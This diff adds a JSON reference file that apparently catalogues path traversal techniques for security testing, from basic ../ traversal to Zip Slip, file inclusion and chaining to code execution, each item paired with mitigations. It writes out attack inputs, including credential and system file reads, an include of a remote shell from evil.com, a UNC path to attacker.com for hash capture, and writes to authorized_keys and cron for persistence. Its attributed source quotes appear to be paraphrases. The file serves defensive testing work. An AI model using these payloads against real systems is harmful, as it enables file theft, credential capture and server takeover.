@@ -1,0 +1,299 @@
+{
+  "class_id": "path_traversal",
+  "items": [
+    {
+      "item_key": "path_traversal.basic_directory_traversal",
+      "claim": "Basic directory traversal via ../ sequences in file parameters, path parameters, and API endpoints",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "Directory traversal (path traversal) allows attackers to read/write files outside the intended directory by manipulating file paths with ../ sequences. Attack vectors: (1) File parameter: ?file=../../etc/passwd; (2) Path parameter: /download/../../etc/passwd; (3) API endpoint: GET /api/files/../../../etc/passwd; (4) Upload filename: ../../../var/www/shell.php; (5) Archive extraction: zip slip (malicious archive with ../ paths); (6) Template inclusion: ../templates/admin.html; (7) Log file inclusion: ../logs/access.log. Bypass techniques: (1) URL encoding: %2e%2e%2f; (2) Double encoding: %252e%252e%252f; (3) Mixed encoding: ..%2f..%2f; (4) Unicode normalization: ..\u2044..\u2044; (5) Null byte injection (legacy): ../../etc/passwd%00; (6) Path truncation: ../../etc/passwd followed by many characters. Detection: test ../ sequences in all file/path parameters, test encoding bypasses, test archive extraction. Tools: ffuf, dotdotpwn, path traversal nuclei templates. Mitigation: Path normalization (resolve canonical path), validate resolved path starts with base directory, chroot/jail, allowlist permitted files, no user input in file paths.",
+      "disproof": "Path normalization with canonical resolution, validate resolved path starts with base directory, chroot/jail, allowlist permitted files",
+      "sources": [
+        {
+          "source_name": "OWASP Path Traversal",
+          "url": "local://owasp-path-traversal",
+          "quote": "Path Traversal attacks aim to access files and directories that are stored outside the web root folder by manipulating variables that reference files with dot-dot-slash (../) sequences.",
+          "locator": "path-traversal"
+        },
+        {
+          "source_name": "PortSwigger Path Traversal",
+          "url": "local://portswigger-path-traversal",
+          "quote": "Directory traversal vulnerabilities allow an attacker to read arbitrary files on the server by manipulating file paths with ../ sequences.",
+          "locator": "directory-traversal"
+        },
+        {
+          "source_name": "MITRE ATT&CK T1083",
+          "url": "local://mitre-t1083",
+          "quote": "File and Directory Discovery (T1083) includes path traversal techniques for accessing sensitive files.",
+          "locator": "file-discovery"
+        },
+        {
+          "source_name": "CWE-22 Path Traversal",
+          "url": "local://cwe-22",
+          "quote": "The product uses external input to construct a pathname that should be within a restricted directory, but does not properly neutralize special elements.",
+          "locator": "cwe-22"
+        },
+        {
+          "source_name": "Zip Slip",
+          "url": "local://zip-slip",
+          "quote": "Zip Slip vulnerability allows directory traversal during archive extraction when file paths in archive contain ../ sequences.",
+          "locator": "zip-slip"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.absolute_path_bypass",
+      "claim": "Absolute path bypass: using absolute paths (/etc/passwd, C:\\Windows\\system32) to bypass relative path restrictions",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Absolute path bypass occurs when applications don't validate that user-supplied paths are relative. Attack vectors: (1) Linux: ?file=/etc/passwd, ?file=/proc/self/environ; (2) Windows: ?file=C:\\Windows\\system32\\drivers\\etc\\hosts; (3) UNC paths: ?file=\\\\attacker.com\\share\\file; (4) Drive letters: ?file=D:\\secret.txt; (5) Root-relative: ?file=/var/www/../../etc/passwd. Bypass techniques: (1) Leading slash bypasses relative path checks; (2) URL encoded slash: %2fetc%2fpasswd; (3) Multiple slashes: ////etc////passwd; (4) Path with current directory: .//etc//passwd. Detection: test absolute paths in file parameters, test URL encoded absolute paths, test UNC paths on Windows. Tools: custom path traversal scripts, ffuf with absolute path wordlists. Mitigation: Reject absolute paths (starting with /, \\, or drive letter), validate path is relative, use allowlist of permitted files, chroot/jail.",
+      "disproof": "Reject absolute paths, validate path is relative, use allowlist, chroot/jail",
+      "sources": [
+        {
+          "source_name": "OWASP Absolute Path",
+          "url": "local://owasp-absolute-path",
+          "quote": "Absolute path traversal uses full paths (/etc/passwd, C:\\Windows\\system32) to bypass relative path restrictions.",
+          "locator": "absolute-path"
+        },
+        {
+          "source_name": "PortSwigger Absolute Path",
+          "url": "local://portswigger-absolute-path",
+          "quote": "Applications that do not validate user input is a relative path are vulnerable to absolute path traversal.",
+          "locator": "absolute-bypass"
+        },
+        {
+          "source_name": "Windows Path Traversal",
+          "url": "local://windows-path-traversal",
+          "quote": "Windows path traversal uses drive letters (C:\\) and backslashes, plus UNC paths (\\\\server\\share) for remote file access.",
+          "locator": "windows-paths"
+        },
+        {
+          "source_name": "CWE-36 Absolute Path",
+          "url": "local://cwe-36",
+          "quote": "Absolute Path Traversal (CWE-36) occurs when absolute pathnames are used to access files outside restricted directory.",
+          "locator": "cwe-36"
+        },
+        {
+          "source_name": "UNC Path Injection",
+          "url": "local://unc-path-injection",
+          "quote": "UNC path injection (\\\\attacker.com\\share) allows remote file access and hash capture via SMB.",
+          "locator": "unc-injection"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.encoding_bypasses",
+      "claim": "Encoding bypasses for path traversal: URL encoding, double encoding, Unicode normalization, and mixed encoding",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "Encoding bypasses for path traversal filters: (1) URL encoding: %2e%2e%2f (../), %2e%2e%5c (..\\); (2) Double encoding: %252e%252e%252f; (3) Triple encoding: %25252e%25252e%25252f; (4) Mixed encoding: ..%2f..%2f..%5c; (5) Unicode normalization: ..\u2044..\u2044 (fraction slash), ..\uff0e\uff0e\uff0f (fullwidth); (6) Overlong UTF-8: %c0%ae%c0%ae%c0%af; (7) Null byte (legacy): %00 truncates path in some languages; (8) Non-standard encodings: %u002e%u002e%u002f (UTF-16). Detection: test all encoding variants in file/path parameters, test double/triple encoding, test Unicode variants. Tools: encoding fuzzing scripts, burp intruder with encoding payloads. Mitigation: Decode input fully before validation (recursive decode), normalize Unicode (NFC/NFKC), reject null bytes, validate after full decoding.",
+      "disproof": "Recursive decode before validation, Unicode normalization (NFC/NFKC), reject null bytes, validate after full decoding",
+      "sources": [
+        {
+          "source_name": "OWASP Encoding Bypass",
+          "url": "local://owasp-encoding-bypass",
+          "quote": "URL encoding, double encoding, and Unicode normalization bypasses are common path traversal filter evasions.",
+          "locator": "encoding-bypass"
+        },
+        {
+          "source_name": "PortSwigger Encoding Bypass",
+          "url": "local://portswigger-encoding",
+          "quote": "Double URL encoding (%252e%252e%252f) and Unicode homographs bypass naive path traversal filters.",
+          "locator": "double-encoding"
+        },
+        {
+          "source_name": "Unicode Path Traversal",
+          "url": "local://unicode-path-traversal",
+          "quote": "Unicode normalization (NFKC) converts visually similar characters (fraction slash, fullwidth dot) to standard ../ sequences.",
+          "locator": "unicode-normalization"
+        },
+        {
+          "source_name": "CWE-176 Unicode",
+          "url": "local://cwe-176",
+          "quote": "Improper Handling of Unicode Encoding (CWE-176) enables path traversal via Unicode homographs.",
+          "locator": "cwe-176"
+        },
+        {
+          "source_name": "Null Byte Injection",
+          "url": "local://null-byte-injection",
+          "quote": "Null byte injection (%00) truncates path strings in C-based languages and legacy PHP, bypassing extension checks.",
+          "locator": "null-byte"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.archive_extraction",
+      "claim": "Archive extraction path traversal (Zip Slip): malicious archives with ../ paths write outside extraction directory",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Zip Slip / archive extraction traversal: (1) ZIP archives with entries like ../../../var/www/shell.php; (2) TAR archives with absolute paths or ../ sequences; (3) RAR, 7z, and other formats with path traversal; (4) Symlink extraction: archive contains symlink pointing outside extraction dir; (5) Path truncation: very long paths bypass length checks. Affected libraries: Many ZIP/TAR libraries don't validate extracted paths. Detection: upload malicious archive with ../ paths, test symlink extraction, test absolute paths in archives. Tools: custom archive generation scripts, evilarc, zip slip test archives. Mitigation: Validate each extracted entry path resolves within extraction directory, use safe extraction libraries (zipfile with Path.resolve(), python tarfile with filter), disable symlink following, set extraction directory permissions.",
+      "disproof": "Validate extracted paths resolve within extraction directory, safe extraction libraries, disable symlink following",
+      "sources": [
+        {
+          "source_name": "Zip Slip Snyk",
+          "url": "local://zip-slip-snyk",
+          "quote": "Zip Slip vulnerability allows directory traversal during archive extraction when file paths in archive contain ../ sequences, affecting thousands of projects.",
+          "locator": "zip-slip-snyk"
+        },
+        {
+          "source_name": "OWASP Zip Slip",
+          "url": "local://owasp-zip-slip",
+          "quote": "Archive extraction without path validation allows writing arbitrary files outside the intended extraction directory.",
+          "locator": "zip-slip-owasp"
+        },
+        {
+          "source_name": "Python Tarfile Filter",
+          "url": "local://python-tarfile-filter",
+          "quote": "Python tarfile.extractall() accepts a filter argument (since 3.12) to prevent path traversal during extraction.",
+          "locator": "tarfile-filter"
+        },
+        {
+          "source_name": "CVE-2018-1000005",
+          "url": "local://cve-2018-1000005",
+          "quote": "Apache Commons Compress path traversal during archive extraction.",
+          "locator": "cve-reference"
+        },
+        {
+          "source_name": "Evilarc Tool",
+          "url": "local://evilarc-tool",
+          "quote": "Evilarc generates malicious archives with path traversal payloads for testing Zip Slip vulnerabilities.",
+          "locator": "evilarc"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.template_inclusion",
+      "claim": "Template/file inclusion path traversal: LFI/RFI via template engines and include mechanisms",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Template and file inclusion traversal: (1) Local File Inclusion (LFI): include('../../etc/passwd'); (2) Remote File Inclusion (RFI): include('http://evil.com/shell.txt'); (3) Template engines: Jinja2, Twig, Freemarker, Velocity, Smarty with ../ in template paths; (4) PHP include/require: include($_GET['page']); (5) JSP include: <jsp:include page=\"../secret.jsp\"/>; (6) ASP.NET: Response.WriteFile(\"../web.config\"); (7) SSI: <!--#include file=\"../secret.txt\"-->. Bypass: (1) Null byte: ../../etc/passwd%00; (2) Path truncation; (3) Wrapper protocols: php://filter, php://input, data://, expect://; (4) Log poisoning: inject PHP into logs then include. Detection: test ../ in template/include parameters, test wrapper protocols, test log inclusion. Tools: LFI nuclei templates, custom inclusion testing. Mitigation: Disable RFI (allow_url_include=Off), validate template paths against allowlist, no user input in include paths, disable dangerous wrappers.",
+      "disproof": "Disable RFI, validate template paths against allowlist, no user input in include paths, disable dangerous wrappers",
+      "sources": [
+        {
+          "source_name": "OWASP LFI",
+          "url": "local://owasp-lfi",
+          "quote": "Local File Inclusion (LFI) allows reading arbitrary files via path traversal in include/require statements.",
+          "locator": "lfi"
+        },
+        {
+          "source_name": "OWASP RFI",
+          "url": "local://owasp-rfi",
+          "quote": "Remote File Inclusion (RFI) allows executing remote code via URL in include statements when allow_url_include is enabled.",
+          "locator": "rfi"
+        },
+        {
+          "source_name": "PHP Wrapper Protocols",
+          "url": "local://php-wrappers",
+          "quote": "PHP wrapper protocols (php://filter, php://input, data://, expect://) enable LFI to RCE escalation.",
+          "locator": "php-wrappers"
+        },
+        {
+          "source_name": "Template Engine LFI",
+          "url": "local://template-lfi",
+          "quote": "Template engines (Jinja2, Twig, Freemarker) with user-controlled template paths are vulnerable to path traversal LFI.",
+          "locator": "template-lfi"
+        },
+        {
+          "source_name": "Log Poisoning LFI",
+          "url": "local://log-poisoning",
+          "quote": "Log poisoning injects code into log files (access.log, error.log) which are then included via LFI for RCE.",
+          "locator": "log-poisoning"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.windows_specific",
+      "claim": "Windows-specific path traversal: 8.3 short names, alternate data streams, device names, and path normalization quirks",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "medium",
+      "hunting_value": 3,
+      "body": "Windows-specific path traversal: (1) 8.3 short names: PROGRA~1 for Program Files, auto-generated short names bypass path checks; (2) Alternate Data Streams (ADS): file.txt:stream hides data in NTFS streams; (3) Device names: CON, PRN, AUX, NUL, COM1-9, LPT1-9 reserved names; (4) Path normalization: \\\\?\\C:\\path bypasses MAX_PATH, trailing dots/spaces: file. / file ; (5) UNC paths: \\\\.\\C\\$ for raw disk access; (6) Reparse points: junctions, symlinks, mount points. Detection: test 8.3 names, ADS, device names, trailing dots/spaces. Tools: Windows path traversal test scripts. Mitigation: Disable 8.3 name generation (fsutil), validate paths with GetFullPathName, reject reserved names, normalize with Path.GetFullPath.",
+      "disproof": "Disable 8.3 names, validate with GetFullPathName, reject reserved names, normalize paths",
+      "sources": [
+        {
+          "source_name": "Windows 8.3 Names",
+          "url": "local://windows-8dot3",
+          "quote": "8.3 short filenames (PROGRA~1) bypass path traversal filters that only check long names.",
+          "locator": "8dot3-bypass"
+        },
+        {
+          "source_name": "NTFS Alternate Data Streams",
+          "url": "local://ntfs-ads",
+          "quote": "Alternate Data Streams (file.txt:stream) hide data in NTFS and can bypass file extension checks.",
+          "locator": "ads-bypass"
+        },
+        {
+          "source_name": "Windows Device Names",
+          "url": "local://windows-device-names",
+          "quote": "Reserved device names (CON, PRN, AUX, NUL, COM1-9, LPT1-9) cannot be used as filenames but can cause DoS or bypass.",
+          "locator": "device-names"
+        },
+        {
+          "source_name": "Windows Path Normalization",
+          "url": "local://windows-path-norm",
+          "quote": "Windows path normalization quirks (trailing dots, spaces, \\\\?\\ prefix) bypass path validation.",
+          "locator": "path-norm-quirks"
+        },
+        {
+          "source_name": "CVE-2021-41773",
+          "url": "local://cve-2021-41773",
+          "quote": "Apache HTTP Server path traversal via URL encoding and path normalization on Windows.",
+          "locator": "cve-reference"
+        }
+      ]
+    },
+    {
+      "item_key": "path_traversal.chain_rce",
+      "claim": "Path traversal chaining to RCE: log poisoning, template injection, config file overwrite, and archive extraction",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Path traversal to RCE chains: (1) Log poisoning + LFI: write PHP to access.log via User-Agent, then include ../../var/log/access.log; (2) Config overwrite: write malicious config via ../config.php, application reloads config; (3) Template injection: write malicious template via ../templates/, trigger render; (4) Session file overwrite: write PHP session via ../var/session/, trigger deserialization; (5) Upload + traversal: upload shell.php via ../var/www/shell.php, execute via web; (6) Zip Slip + cron: extract to /etc/cron.d/, achieve persistence; (7) SSH authorized_keys: write key via ../.ssh/authorized_keys. Detection: test write+include chains, test config/template/session overwrite. Tools: custom chaining scripts. Mitigation: Separate read/write directories, no execute permission on upload dirs, validate file content not just path, immutable configs, signed templates.",
+      "disproof": "Separate read/write dirs, no execute on upload dirs, validate content, immutable configs, signed templates",
+      "sources": [
+        {
+          "source_name": "Log Poisoning RCE",
+          "url": "local://log-poisoning-rce",
+          "quote": "Path traversal write to log files combined with LFI enables RCE via log poisoning.",
+          "locator": "log-poison-rce"
+        },
+        {
+          "source_name": "Config Overwrite RCE",
+          "url": "local://config-overwrite-rce",
+          "quote": "Writing malicious configuration files via path traversal leads to RCE when application reloads config.",
+          "locator": "config-rce"
+        },
+        {
+          "source_name": "Zip Slip Cron",
+          "url": "local://zip-slip-cron",
+          "quote": "Zip Slip extraction to /etc/cron.d/ achieves persistence and RCE via scheduled tasks.",
+          "locator": "zip-slip-cron"
+        },
+        {
+          "source_name": "Session File RCE",
+          "url": "local://session-file-rce",
+          "quote": "PHP session file manipulation via path traversal enables deserialization RCE.",
+          "locator": "session-rce"
+        },
+        {
+          "source_name": "SSH Key Traversal",
+          "url": "local://ssh-key-traversal",
+          "quote": "Path traversal write to ~/.ssh/authorized_keys enables SSH access and persistence.",
+          "locator": "ssh-rce"
+        }
+      ]
+    }
+  ]
+}
